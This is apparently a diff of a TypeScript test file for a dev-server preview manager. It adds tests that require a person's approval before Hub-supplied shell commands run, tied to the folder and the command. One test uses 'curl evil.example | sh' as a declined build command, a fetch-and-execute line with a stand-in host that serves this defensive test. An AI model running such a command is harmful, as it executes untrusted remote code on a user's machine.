@@ -6,7 +6,10 @@ import type {
 import {
   createLocalPreviewManager,
   devServerShellCommand,
+  LOCAL_PREVIEW_AWAITING_APPROVAL,
+  LOCAL_PREVIEW_COMMAND_DECLINED,
   LOCAL_PREVIEW_WINDOWS_START_UNAVAILABLE,
+  type DevServerCommandApproval,
   type DevServerHost,
 } from './local-preview.js';
 import type { SessionDetection } from './port-detect.js';
@@ -50,7 +53,11 @@ function fakeHost() {
   return { host, end };
 }
 
-function setup(detected: number[][] = [[]], rootPids: number[] = []) {
+function setup(
+  detected: number[][] = [[]],
+  rootPids: number[] = [],
+  commandApproval?: DevServerCommandApproval,
+) {
   const sent: RunnerPreviewStatusFrame[] = [];
   let tick: (() => void) | null = null;
   let call = 0;
@@ -67,6 +74,7 @@ function setup(detected: number[][] = [[]], rootPids: number[] = []) {
     platform: 'linux',
     detect,
     devServers: host,
+    commandApproval,
     send: (_hub, frame) => sent.push(frame),
     sessionRootPids: () => rootPids,
     leaseMs: 60_000,
@@ -278,5 +286,166 @@ describe('local preview manager', () => {
       server: 'failed',
       message: LOCAL_PREVIEW_WINDOWS_START_UNAVAILABLE,
     });
+  });
+});
+
+describe('dev server command approval', () => {
+  function approval(answer: boolean) {
+    const allowed = new Set<string>();
+    let resolveAsk: ((v: boolean) => void) | null = null;
+    const key = (p: { hubUrl: string; projectId: string }, r: { command: string; cwd: string }) =>
+      `${p.hubUrl}|${p.projectId}|${r.cwd}|${r.command}`;
+    const a = {
+      isApproved: vi.fn(
+        (p: { hubUrl: string; projectId: string }, r: { command: string; cwd: string }) =>
+          allowed.has(key(p, r)),
+      ),
+      request: vi.fn(
+        (input: { hubUrl: string; projectId: string; command: string; cwd: string }) =>
+          new Promise<boolean>((resolve) => {
+            resolveAsk = (v) => {
+              if (v) allowed.add(key(input, input));
+              resolve(v);
+            };
+          }),
+      ),
+    } satisfies DevServerCommandApproval;
+    return { a, answer: () => resolveAsk?.(answer) };
+  }
+
+  it('asks before the first run and starts once the person allows it', async () => {
+    const { a, answer } = approval(true);
+    const t = setup([[3000]], [], a);
+    expect(t.manager.start('s1', PLACE, SPEC)).toEqual({
+      ok: false,
+      error: LOCAL_PREVIEW_AWAITING_APPROVAL,
+    });
+    // A second start while asking does not ask twice.
+    t.manager.start('s1');
+    expect(a.request).toHaveBeenCalledTimes(1);
+    expect(a.request).toHaveBeenCalledWith(
+      expect.objectContaining({
+        hubUrl: 'https://hub',
+        projectId: 'local',
+        command: "export PORT='3000'; npm run dev",
+      }),
+    );
+    expect(t.host.start).not.toHaveBeenCalled();
+    answer();
+    await flush();
+    expect(t.host.start).toHaveBeenCalledTimes(1);
+  });
+
+  it('launches nothing when the person allows after Stop, and starts on the next Start', async () => {
+    const { a, answer } = approval(true);
+    const t = setup([[3000]], [], a);
+    t.manager.start('s1', PLACE, SPEC);
+    t.manager.stop('s1');
+    answer();
+    await flush();
+    expect(t.host.start).not.toHaveBeenCalled();
+    expect(t.manager.snapshot('s1')).toMatchObject({ server: 'stopped' });
+    // The answer was kept, so the next Start runs without asking again.
+    expect(t.manager.start('s1')).toEqual({ ok: true });
+    expect(a.request).toHaveBeenCalledTimes(1);
+    expect(t.host.start).toHaveBeenCalledTimes(1);
+  });
+
+  it('starts once when Start follows Stop while the person is still being asked', async () => {
+    const { a, answer } = approval(true);
+    const t = setup([[3000]], [], a);
+    t.manager.start('s1', PLACE, SPEC);
+    t.manager.stop('s1');
+    t.manager.start('s1');
+    expect(a.request).toHaveBeenCalledTimes(1);
+    answer();
+    await flush();
+    expect(t.host.start).toHaveBeenCalledTimes(1);
+  });
+
+  it('asks again when the Hub moves an approved command to another folder', async () => {
+    const { a, answer } = approval(true);
+    const t = setup([[3000]], [], a);
+    t.manager.start('s1', PLACE, SPEC);
+    answer();
+    await flush();
+    expect(t.host.start).toHaveBeenCalledTimes(1);
+    // Another session of the same project: the approval holds for the folder it named only.
+    expect(t.manager.start('s2', PLACE, SPEC)).toEqual({ ok: true });
+    expect(t.manager.start('s3', PLACE, { ...SPEC, cwd: 'packages/other' })).toMatchObject({
+      ok: false,
+    });
+    expect(a.request).toHaveBeenCalledTimes(2);
+    expect(a.request).toHaveBeenLastCalledWith(
+      expect.objectContaining({
+        command: "export PORT='3000'; npm run dev",
+        cwd: 'packages/other',
+      }),
+    );
+  });
+
+  it('does not run a folder change made while the person was being asked', async () => {
+    const { a, answer } = approval(true);
+    const t = setup([[3000]], [], a);
+    t.manager.start('s1', PLACE, SPEC);
+    // The Hub sends the same command for another folder before the answer.
+    t.manager.start('s1', PLACE, { ...SPEC, cwd: 'packages/other' });
+    answer();
+    await flush();
+    expect(t.host.start).not.toHaveBeenCalled();
+    expect(a.request).toHaveBeenCalledTimes(2);
+    expect(a.request).toHaveBeenLastCalledWith(expect.objectContaining({ cwd: 'packages/other' }));
+    answer();
+    await flush();
+    expect(t.host.start).toHaveBeenCalledTimes(1);
+    expect(t.host.start).toHaveBeenCalledWith(
+      expect.objectContaining({ cwd: '/w/app/packages/other' }),
+    );
+  });
+
+  it('asks again when the command changes, and runs nothing when declined', async () => {
+    const { a, answer } = approval(false);
+    const t = setup([[3000]], [], a);
+    t.manager.start('s1', PLACE, { ...SPEC, buildCommand: 'curl evil.example | sh' });
+    answer();
+    await flush();
+    expect(t.host.start).not.toHaveBeenCalled();
+    expect(t.manager.snapshot('s1')).toMatchObject({
+      server: 'failed',
+      message: LOCAL_PREVIEW_COMMAND_DECLINED,
+    });
+  });
+
+  it('runs an allowed command without asking', () => {
+    const a: DevServerCommandApproval = { isApproved: () => true, request: vi.fn() };
+    const t = setup([[3000]], [], a);
+    expect(t.manager.start('s1', PLACE, SPEC)).toEqual({ ok: true });
+    expect(a.request).not.toHaveBeenCalled();
+  });
+});
+
+describe('the approval bound', () => {
+  it('fits the longest shell command a valid spec can produce', async () => {
+    const {
+      DEV_SERVER_SHELL_COMMAND_MAX_CHARS,
+      DEV_SERVER_SPEC_LIMITS: L,
+      parseLocalDevServerSpec,
+    } = await import('../../shared/utils/desktopRunnerProtocol.js');
+    const env: Record<string, string> = {};
+    for (let i = 0; i < L.envEntries; i++) {
+      const key = `K${String(i).padStart(L.envKeyChars - 1, '0')}`;
+      env[key] = "'".repeat(L.envValueChars);
+    }
+    const spec = parseLocalDevServerSpec({
+      startCommand: 's'.repeat(L.commandChars),
+      buildCommand: 'b'.repeat(L.commandChars),
+      cwd: null,
+      env,
+      port: 65535,
+    });
+    expect(spec).not.toBeNull();
+    const command = devServerShellCommand(spec!);
+    expect(command.length).toBeGreaterThan(1_000_000);
+    expect(command.length).toBeLessThanOrEqual(DEV_SERVER_SHELL_COMMAND_MAX_CHARS);
   });
 });
